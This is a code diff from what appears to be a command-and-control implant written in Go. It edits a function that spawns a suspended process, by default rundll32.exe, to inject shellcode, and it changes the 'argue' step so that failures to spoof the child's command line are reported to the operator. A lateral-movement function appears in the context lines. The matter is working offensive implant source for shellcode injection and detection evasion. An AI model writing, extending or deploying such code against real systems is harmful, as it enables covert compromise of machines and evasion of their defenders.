@@ -347,12 +347,7 @@ func spawnProcess(targetExe string, shellcode []byte, technique string) string {
 	if len(shellcode) == 0 {
 		return "empty shellcode"
 	}
-	if targetExe == "" {
-		targetExe = spawnTargetOrDefault("")
-	}
-	if targetExe == "" {
-		targetExe = "rundll32.exe"
-	}
+	targetExe = spawnImageFor(targetExe, "rundll32.exe")
 
 	exePath := targetExe
 	if !strings.Contains(targetExe, "\\") {
@@ -485,11 +480,12 @@ func spawnProcess(targetExe string, shellcode []byte, technique string) string {
 
 	// argue: rewrite the command line the suspended child exposes. This must
 	// happen before ResumeThread — after it, the child owns the PEB and a
-	// concurrent write can be torn. A failure is reported, never silently
-	// ignored: an operator who set argue must know it did not apply.
+	// concurrent write can be torn. A failure is never silent: an operator who
+	// set argue must know it did not apply, so it reaches the task result.
+	argueNote := ""
 	if disguise := currentArgue(); disguise != "" {
-		if err := argueChildCommandLine(hProc, disguise); err != nil && Debug {
-			fmt.Printf("[!] argue failed: %v\n", err)
+		if err := argueChildCommandLine(hProc, disguise); err != nil {
+			argueNote = fmt.Sprintf(" (argue NOT applied: %v)", err)
 		}
 	}
 
@@ -497,7 +493,7 @@ func spawnProcess(targetExe string, shellcode []byte, technique string) string {
 	procCloseHandle.Call(hThread)
 	procCloseHandle.Call(hProc)
 
-	return fmt.Sprintf("spawned pid %d", dwPID)
+	return fmt.Sprintf("spawned pid %d%s", dwPID, argueNote)
 }
 
 func lateralMove(spec string) (string, error) {
